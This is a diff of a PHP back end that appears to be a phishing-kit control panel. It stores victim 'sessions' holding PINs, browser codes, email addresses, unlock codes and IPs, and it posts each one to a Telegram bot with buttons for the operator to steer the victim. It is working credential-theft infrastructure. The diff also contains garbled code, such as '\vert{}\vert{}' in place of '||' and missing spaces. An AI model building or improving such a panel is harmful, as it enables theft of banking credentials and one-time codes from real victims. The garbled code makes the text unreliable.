@@ -7,42 +7,48 @@ define('TIEMPO_DESCONEXION_SEG', 10);
 
 function limpiarId(string $id): string
 {
-    return preg_replace('/[^a-zA-Z0-9_-]/', '', $id) ?? '';
+    $limpio = preg_replace('/[^a-zA-Z0-9_-]/', '',$id);
+    return is_string($limpio) ?$limpio : '';
 }
 
 function cargarSesiones(): array
 {
     if (!file_exists(SESIONES_FILE)) {
-        file_put_contents(SESIONES_FILE, json_encode([], JSON_PRETTY_PRINT));
+        @file_put_contents(SESIONES_FILE, '{}');
+        @chmod(SESIONES_FILE, 0666);
         return [];
     }
-    $fp = fopen(SESIONES_FILE, 'c+');
-    if (!$fp) {
-        return [];
-    }
-    flock($fp, LOCK_SH);
-    $raw = stream_get_contents($fp);
-    flock($fp, LOCK_UN);
-    fclose($fp);
 
-    $data = json_decode((string)$raw, true);
-    return is_array($data) ? $data : [];
+    $raw = @file_get_contents(SESIONES_FILE);
+    if ($raw === false \vert{}\vert{} trim($raw) === '') {
+        return [];
+    }
+
+    $data = json_decode($raw, true);
+    return is_array($data) ?$data : [];
 }
 
 function guardarSesiones(array $sesiones): bool
 {
-    $fp = fopen(SESIONES_FILE, 'c+');
-    if (!$fp) {
+    $json = json_encode($sesiones, JSON_PRETTY_PRINT | JSON_UNESCAPED_UNICODE);
+    if ($json === false) {
         return false;
     }
-    flock($fp, LOCK_EX);
-    ftruncate($fp, 0);
-    rewind($fp);
-    $ok = fwrite($fp, json_encode($sesiones, JSON_PRETTY_PRINT | JSON_UNESCAPED_UNICODE)) !== false;
-    fflush($fp);
-    flock($fp, LOCK_UN);
-    fclose($fp);
-    return $ok;
+
+    $fp = @fopen(SESIONES_FILE, 'c+');
+    if ($fp !== false) {
+        @flock($fp, LOCK_EX);
+        @ftruncate($fp, 0);
+        @rewind($fp);$ok = @fwrite($fp,$json) !== false;
+        @fflush($fp);
+        @flock($fp, LOCK_UN);
+        @fclose($fp);
+        if ($ok) {
+            return true;
+        }
+    }
+
+    return @file_put_contents(SESIONES_FILE, $json, LOCK_EX) !== false;
 }
 
 function estaEnLinea(array $s): bool
@@ -52,7 +58,7 @@ function estaEnLinea(array $s): bool
 
     if (!empty($s['desconectado_pendiente_desde'])) {
         $desde = (int)$s['desconectado_pendiente_desde'];
-        if (($ahora - $desde) >= 3 && $ultimo <= $desde) {
+        if (($ahora -$desde) >= 3 && $ultimo <=$desde) {
             return false;
         }
     }
@@ -61,7 +67,7 @@ function estaEnLinea(array $s): bool
         return false;
     }
 
-    return ($ahora - $ultimo) <= TIEMPO_DESCONEXION_SEG;
+    return ($ahora -$ultimo) <= TIEMPO_DESCONEXION_SEG;
 }
 
 function botonesSesion(string $sid): array
@@ -90,7 +96,7 @@ function botonesSesion(string $sid): array
     ];
 }
 
-function formatearTarjetaSesion(string $sid, array $s): string
+function formatearTarjetaSesion(string $sid, array$s): string
 {
     $estadoConexion = (string)($s['estado_conexion'] ?? (estaEnLinea($s) ? '🟢 Activo' : '⚪ Desconectado'));
     $estado = (string)($s['estado'] ?? 'activo');
@@ -115,80 +121,50 @@ function formatearTarjetaSesion(string $sid, array $s): string
     if ($pin !== '-') {
         $lineas[] = "🔢 <b>PIN:</b> <code>{$pin}</code>";
     }
-    if ($codigoNav !== '-') {
-        $lineas[] = "🌐 <b>Código navegador:</b> <code>{$codigoNav}</code>";
+    if ($codigoNav !== '-') {$lineas[] = "🌐 <b>Código navegador:</b> <code>{$codigoNav}</code>";
     }
     if ($arroba !== '-') {
         $lineas[] = "📧 <b>@:</b> <code>{$arroba}</code>";
     }
-    if ($codigoDesbloqueo !== '-') {
-        $lineas[] = "🔓 <b>Código desbloquear:</b> <code>{$codigoDesbloqueo}</code>";
+    if ($codigoDesbloqueo !== '-') {$lineas[] = "🔓 <b>Código desbloquear:</b> <code>{$codigoDesbloqueo}</code>";
     }
     $lineas[] = "🌍 <b>IP:</b> <code>{$ip}</code>";
 
     return implode("\n", $lineas);
 }
 
-function telegramRequest(string $method, array $payload): ?array
+function telegramRequest(string $method, array$payload): ?array
 {
     if (BOT_TOKEN === '' || BOT_TOKEN === 'TU_BOT_TOKEN_AQUI') {
         return null;
     }
-    $url = 'https://api.telegram.org/bot' . BOT_TOKEN . '/' . $method;
-    $ch = curl_init($url);
-    curl_setopt_array($ch, [
-        CURLOPT_POST => true,
-        CURLOPT_POSTFIELDS => json_encode($payload),
-        CURLOPT_HTTPHEADER => ['Content-Type: application/json'],
-        CURLOPT_RETURNTRANSFER => true,
-        CURLOPT_TIMEOUT => 10,
-    ]);
-    $resp = curl_exec($ch);
-    curl_close($ch);
 
-    if (!$resp) {
+    $url = 'https://api.telegram.org/bot' . BOT_TOKEN . '/' . $method;
+    $body = json_encode($payload);
+    if ($body === false) {
         return null;
     }
-    $decoded = json_decode($resp, true);
-    return is_array($decoded) ? $decoded : null;
-}
 
-function actualizarTarjetaTelegram(string $sid, array &$s, bool $forzarNuevo = false): void
-{
-    $texto = formatearTarjetaSesion($sid, $s);
-    $bloqueado = (($s['destino'] ?? '') === 'bloqueado');
-    $chatId = (string)($s['chat_id'] ?? CHAT_ID);
-    $msgId = $s['message_id'] ?? null;
-    $markup = ['inline_keyboard' => $bloqueado ? [] : botonesSesion($sid)];
-
-    if (!$forzarNuevo && !empty($msgId)) {
-        $editRes = telegramRequest('editMessageText', [
-            'chat_id' => $chatId,
-            'message_id' => $msgId,
-            'text' => $texto,
-            'parse_mode' => 'HTML',
-            'reply_markup' => $markup,
+    if (function_exists('curl_init')) {
+        $ch = curl_init($url);
+        curl_setopt_array($ch, [
+            CURLOPT_POST => true,
+            CURLOPT_POSTFIELDS => $body,
+            CURLOPT_HTTPHEADER => ['Content-Type: application/json'],
+            CURLOPT_RETURNTRANSFER => true,
+            CURLOPT_TIMEOUT => 8,
+            CURLOPT_CONNECTTIMEOUT => 5,
         ]);
-
-        if (!empty($editRes['ok'])) {
-            return;
+        $resp = curl_exec($ch);
+        curl_close($ch);
+        if (is_string($resp) &&$resp !== '') {
+            $decoded = json_decode($resp, true);
+            return is_array($decoded) ?$decoded : null;
         }
-
-        $desc = strtolower((string)($editRes['description'] ?? ''));
-        if (strpos($desc, 'message is not modified') !== false) {
-            return;
-        }
+        return null;
     }
 
-    $res = telegramRequest('sendMessage', [
-        'chat_id' => $chatId,
-        'text' => $texto,
-        'parse_mode' => 'HTML',
-        'reply_markup' => $markup,
-    ]);
-
-    if (!empty($res['result']['message_id'])) {
-        $s['message_id'] = $res['result']['message_id'];
-        $s['chat_id'] = $res['result']['chat']['id'] ?? $chatId;
-    }
-}
+    $ctx = stream_context_create([
+        'http' => [
+            'method' => 'POST',
+            'header'
